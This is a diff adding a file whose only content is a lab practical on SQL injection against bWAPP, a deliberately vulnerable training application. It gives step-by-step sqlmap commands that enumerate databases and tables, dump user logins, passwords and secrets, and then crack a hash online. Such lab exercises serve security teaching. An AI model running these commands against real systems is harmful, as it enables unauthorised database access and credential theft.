@@ -1,0 +1,68 @@
+'''
+AIM: Practical on injecting Code in Data Driven Applications: SQL Injection
+____________________________________________________________________________
+
+Target URL: https://bwapp.hakhub.net/
+
+Step 1: Login using Username & Password, if not available create one
+
+Step 2: Select for SQL Injection: (Login Form/User) & Click on Hack
+
+Step 3: First Check by logging using your username & password
+
+Step 4: Give ' as an input in Login & password text field, click on Login button and
+check the output.
+
+If this Error occurs means, the SQL Injection can be vulnerable to this Web Page.
+
+Step 5: Launch BurpSuite Application & Turn on the intercept. Enter Login Details
+again & click on Login button and check the request in BurpSuite.
+
+Note and Copy the Cookies & login data line
+
+Cookie: PHPSESSID=q87a2pamdjs0vqor18v8nijudO
+
+login=hack&password=hack&form=submit
+
+Step 6: Starting SQLMap tool to perform SQL Injection
+
+Step 7: Enter following Command to fetch Database Names using SQLMap
+
+sqlmap -u "https://bwapp.hakhub.net/sqli_16.php" --cookie="security_level=0; 
+PHPSESSID=q87a2pamdjsovqor18v8nijud0" --data "login=hack&password=hack&form=submit" --dbs
+
+Type 'n' for all & Hit Enter
+
+All Database Names fetched Successfully
+
+Step 8: Choosing bWAPP Database, Enter the Following Command to fetch Tables
+
+sqlmap -u "https://bwapp.hakhub.net/sqli_16.php" --cookie="security_level=0; 
+PHPSESSID=q87a2pamdjsovqor18v8nijud0" --data "login=hack&password=hack&form=submit" -D bWAPP --tables
+
+Step 9: Fetching Users Table & its Columns, Enter the Following Command
+
+sqlmap -u "https://bwapp.hakhub.net/sqli_16.php" --cookie="security_level=0; 
+PHPSESSID=q87a2pamdjsovqor18v8nijud0" --data "login=hack&password=hack&form=submit" -D bWAPP -T users --columns
+
+Step 10: Finally dump the Users Table's Columns containing login, password &
+secret, Enter the Following Command
+
+sqlmap -u "https://bwapp.hakhub.net/sqli_16.php" --cookie="security_level=0; 
+PHPSESSID=q87a2pamdjsovqor18v8nijud0" --data "login=hack&password=hack&form=submit" 
+-D bWAPP -T users -C login,password,secret --dump
+
+Let's Select one User & try to Crack Hash Encrypted Password
+
+Step 11: At last, visit https://crackstation.net/ & Paste the Copied Hash Password
+& Check the "I am not a Robot" & Click on Crack Hashes
+
+SQL Injection with Password Cracking Successful!
+
+
+
+
+
+
+
+'''
